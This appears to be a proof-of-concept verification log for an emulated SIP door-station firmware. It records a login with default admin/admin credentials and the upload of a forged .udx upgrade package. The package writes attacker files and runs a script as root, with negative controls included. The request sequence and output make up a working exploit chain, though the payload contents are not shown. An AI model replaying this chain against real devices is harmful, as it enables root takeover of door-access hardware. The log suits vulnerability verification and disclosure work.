@@ -1,0 +1,173 @@
+=== boot: qemu pid=356712, hostfwd 127.0.0.1:60123 -> 10.0.2.15:80, HTTP window after 32.03222607448697 s ===
+
+### step 1: unauthenticated GET /
+$ request (via hostfwd 127.0.0.1 -> 10.0.2.15:80):
+GET / HTTP/1.0
+Host: 10.0.2.15
+Connection: close
+--- response (452 bytes):
+HTTP/1.1 401 Unauthorized
+Server: IPCamera-Webs/2.5.0 PeerSec-OpenSSL/3.1.3-OPEN
+Date: Tue Dec 29 00:48:47 2026
+WWW-Authenticate: Digest realm="DS07P-LP SIP Door Station - 525400092201", domain="IPC0",qop="auth", nonce="e37b8841b438f05cded0c3bdab4646dd", opaque="84C1d4BEb538b214",algorithm="MD5", stale="FALSE"
+Pragma: no-cache
+Cache-Control: no-cache
+Content-Type: text/html
+Set-Cookie: login=0
+Set-Cookie: logouttimeout=900
+
+Unauthorized
+
+### before login | guest command: echo "--- factory-default state of the emulated device: /tmp before the upload ---"
+--- factory-default state of the emulated device: /tmp before the upload ---
+--- rc=0
+
+### before login | guest command: ls -la /tmp
+total 4
+drwxrwxrwt    2 root     root            60 Dec 29 00:48 .
+drwxr-xr-x   21 root     root             0 Dec 29 00:48 ..
+-rw-r--r--    1 root     root           178 Dec 29 00:48 wpa_supplicant.conf
+--- rc=0
+
+### before login | guest command: echo "--- account table in the configuration ix3000 wrote at start-up ('load default parameters') ---"
+--- account table in the configuration ix3000 wrote at start-up ('load default parameters') ---
+--- rc=0
+
+### before login | guest command: strings -n 3 /config/param/myparams | head -8
+1000
+2.1.3.8(20230703)
+IPC0
+admin
+admin
+user1
+user2
+user3
+--- rc=0
+
+### step 2: PoC package uploaded WITHOUT any credential (no Authorization header)
+$ request (via hostfwd 127.0.0.1 -> 10.0.2.15:80):
+POST /cgi-bin/upgrade_cgi?&e8ecc76a HTTP/1.0
+Host: 10.0.2.15
+Content-Type: multipart/form-data; boundary=----B0922B0UNDARY
+Content-Length: 1671
+Connection: close
+$ uploaded poc.udx: 1515 bytes, sha256 85dffcb5fea65ac88cd158f71c5dcf427b95919cc75223d7073c6e26311b580b
+--- response (452 bytes):
+HTTP/1.1 401 Unauthorized
+Server: IPCamera-Webs/2.5.0 PeerSec-OpenSSL/3.1.3-OPEN
+Date: Tue Dec 29 00:48:47 2026
+WWW-Authenticate: Digest realm="DS07P-LP SIP Door Station - 525400092201", domain="IPC0",qop="auth", nonce="e37b8841b438f05cded0c3bdab4646dd", opaque="84C1d4BEb538b214",algorithm="MD5", stale="FALSE"
+Pragma: no-cache
+Cache-Control: no-cache
+Content-Type: text/html
+Set-Cookie: login=0
+Set-Cookie: logouttimeout=900
+
+Unauthorized
+
+### step 3: login: Digest admin / 'admin'  -> GET /
+$ request (via hostfwd 127.0.0.1 -> 10.0.2.15:80):
+GET / HTTP/1.0
+Host: 10.0.2.15
+Authorization: Digest username="admin", realm="DS07P-LP SIP Door Station - 525400092201", nonce="e37b8841b438f05cded0c3bdab4646dd", uri="/", qop=auth, nc=00000001, cnonce="0a4f1136", response="e6322ebc1d42c41def3ce4e0f9ec4f28", opaque="84C1d4BEb538b214"
+Connection: close
+--- response (281 bytes):
+HTTP/1.0 302 Redirect
+Server: IPCamera-Webs/2.5.0 PeerSec-OpenSSL/3.1.3-OPEN
+Date: Tue Dec 29 00:48:47 2026
+Pragma: no-cache
+Cache-Control: no-cache
+Content-Type: text/html
+Location: http://10.0.2.15/login.asp
+Set-Cookie: login=1
+Set-Cookie: logouttimeout=900
+
+Redirect
+
+### step 4: negative control bad_length: poc_bad_len.udx, Administrator (Digest)
+$ request (via hostfwd 127.0.0.1 -> 10.0.2.15:80):
+POST /cgi-bin/upgrade_cgi?&d4411a52 HTTP/1.0
+Host: 10.0.2.15
+Content-Type: multipart/form-data; boundary=----B0922B0UNDARY
+Authorization: Digest username="admin", realm="DS07P-LP SIP Door Station - 525400092201", nonce="e37b8841b438f05cded0c3bdab4646dd", uri="/cgi-bin/upgrade_cgi?&d4411a52", qop=auth, nc=00000002, cnonce="0a4f1136", response="921f6ab90b66e06c06a0f3bec1b48c3c", opaque="84C1d4BEb538b214"
+Content-Length: 1687
+Connection: close
+$ uploaded poc_bad_len.udx: 1515 bytes, sha256 88d69ceda12c86e8c6e7156e3149d6700e033d5dd15679c116f1090fc5e57cc2
+--- response (94 bytes):
+HTTP/1.0 200 OK
+Content-Type:text/plain
+
+Request failed: The upgrade file is not correct!
+
+### step 5: negative control bad_magic: poc_bad_magic.udx, Administrator (Digest)
+$ request (via hostfwd 127.0.0.1 -> 10.0.2.15:80):
+POST /cgi-bin/upgrade_cgi?&9710c26e HTTP/1.0
+Host: 10.0.2.15
+Content-Type: multipart/form-data; boundary=----B0922B0UNDARY
+Authorization: Digest username="admin", realm="DS07P-LP SIP Door Station - 525400092201", nonce="e37b8841b438f05cded0c3bdab4646dd", uri="/cgi-bin/upgrade_cgi?&9710c26e", qop=auth, nc=00000003, cnonce="0a4f1136", response="d157db5c9ca2ac54a010d9461192bfca", opaque="84C1d4BEb538b214"
+Content-Length: 1691
+Connection: close
+$ uploaded poc_bad_magic.udx: 1515 bytes, sha256 85270f107031bb7ca4583963877a73c900da8e2ebb5a308fe8c5fcbd598437ed
+--- response (94 bytes):
+HTTP/1.0 200 OK
+Content-Type:text/plain
+
+Request failed: The upgrade file is not correct!
+
+### step 6: PoC: attacker-forged .udx (records: /tmp/b09_22_written_by_udx, run_once.sh), Administrator (Digest admin)
+$ request (via hostfwd 127.0.0.1 -> 10.0.2.15:80):
+POST /cgi-bin/upgrade_cgi?&0d8a2c87 HTTP/1.0
+Host: 10.0.2.15
+Content-Type: multipart/form-data; boundary=----B0922B0UNDARY
+Authorization: Digest username="admin", realm="DS07P-LP SIP Door Station - 525400092201", nonce="e37b8841b438f05cded0c3bdab4646dd", uri="/cgi-bin/upgrade_cgi?&0d8a2c87", qop=auth, nc=00000004, cnonce="0a4f1136", response="729a44c70e580d81fa882bd730c4bce2", opaque="84C1d4BEb538b214"
+Content-Length: 1671
+Connection: close
+$ uploaded poc.udx: 1515 bytes, sha256 85dffcb5fea65ac88cd158f71c5dcf427b95919cc75223d7073c6e26311b580b
+--- response (105 bytes):
+HTTP/1.0 200 OK
+Content-Type:text/plain
+
+OK,Device is rebooting
+Filename = poc.udx
+Size = 1515 bytes
+
+### console.log lines printed by the vendor ix3000 (update path):
+console.log:79: 2026-12-29 00:48:23 <NOTICE> SS_NETMAIN_Update_Linux: /usr/kernel.img Begin ......
+console.log:89: 2026-12-29 00:48:23 <NOTICE> BEG UPDATE LINUX KERNEL!
+console.log:92: 2026-12-29 00:48:23 <ERROR > SS_NETMAIN_Update_Linux  end  failure
+console.log:93: 2026-12-29 00:48:23 <ERROR > UPDATE LINUX KERNEL FAILED!
+console.log:2926: executeDbRequest: CREATE TABLE IF NOT EXISTS keys (id INTEGER PRIMARY KEY, value INTEGER)
+console.log:5813: Bruteforce checker: IP=10.0.2.2(), errorCount=0
+console.log:5814: 2026-12-29 00:48:47 <DEBUG > Request: /, invalid auth '' ''
+console.log:5911: 2026-12-29 00:48:47 <DEBUG > Request: /cgi-bin/upgrade_cgi?&e8ecc76a, invalid auth '' ''
+console.log:5912: Bruteforce checker: IP=10.0.2.2(10.0.2.2), errorCount=1
+console.log:5916: websDone(401): path = /cgi-bin/upgrade_cgi, url = /cgi-bin/upgrade_cgi?&e8ecc76a, sid = 1
+console.log:5919: 2026-12-29 00:48:47 <DEBUG > Request: /, userLevel = 3
+console.log:5925: 2026-12-29 00:48:47 <DEBUG > Request: /cgi-bin/upgrade_cgi?&d4411a52, userLevel = 3
+console.log:5926: upgrade_cgi: filename = poc_bad_len.udx!
+console.log:5928: ...................Upgrade!...................
+console.log:5930: Filename=/poc_bad_len.udx  ....... fileLen:1515
+console.log:5937: 2026-12-29 00:48:47 <ERROR > Upgrade file poc_bad_len.udx is invalid!
+console.log:5938: websDone(200): path = /cgi-bin/upgrade_cgi, url = /cgi-bin/upgrade_cgi?&d4411a52, sid = 1
+console.log:7035: 2026-12-29 00:48:51 <DEBUG > Request: /cgi-bin/upgrade_cgi?&9710c26e, userLevel = 3
+console.log:7036: upgrade_cgi: filename = poc_bad_magic.udx!
+console.log:7038: ...................Upgrade!...................
+console.log:7040: Filename=/poc_bad_magic.udx  ....... fileLen:1515
+console.log:7046: 2026-12-29 00:48:51 <ERROR > Unable to update firmware, invalid header flags 12345679 12345678
+console.log:7049: websDone(200): path = /cgi-bin/upgrade_cgi, url = /cgi-bin/upgrade_cgi?&9710c26e, sid = 1
+console.log:7051: 2026-12-29 00:48:51 <ERROR > Upgrade file poc_bad_magic.udx is invalid!
+console.log:8158: 2026-12-29 00:48:55 <DEBUG > Request: /cgi-bin/upgrade_cgi?&0d8a2c87, userLevel = 3
+console.log:8160: upgrade_cgi: filename = poc.udx!
+console.log:8162: ...................Upgrade!...................
+console.log:8165: Filename=/poc.udx  ....... fileLen:1515
+console.log:8169: 2026-12-29 00:48:55 <DEBUG > Ready SS_NETMAIN_Update_PathFileEx
+console.log:8184: SS_NETMAIN_WriteFileToFlash: /tmp/b09_22_written_by_udx nWriteLen=90, nFileLen=90
+console.log:8189: 2026-12-29 00:48:55 <INFO  > EVENT:000:SS_NETMAIN_Update_PathFileEx: /tmp/b09_22_written_by_udx success
+console.log:8206: SS_NETMAIN_WriteFileToFlash: /tmp/run_once.sh nWriteLen=785, nFileLen=785
+console.log:8222: 2026-12-29 00:48:55 <DEBUG > UPDATE PathFileEx DONE!
+console.log:8223: 2026-12-29 00:48:55 <INFO  > EVENT:000:Firmware upgrade file /poc.udx success
+console.log:8226: websDone(200): path = /cgi-bin/upgrade_cgi, url = /cgi-bin/upgrade_cgi?&0d8a2c87, sid = 1
+console.log:8231: B09-22 POC MARKER: forged .udx accepted, run_once.sh record is executing
+console.log:8232: B09-22 POC MARKER: Uid:	0	0	0	0 uid=0(root) gid=0(root)
+console.log:8233: B09-22 POC MARKER: files written from the package records:
+console.log:8236: B09-22 POC MARKER: content of the other record (/tmp/b09_22_written_by_udx): this file was written by an attacker-controlled .udx record (SS_NETMAIN_WriteFileToFlash)
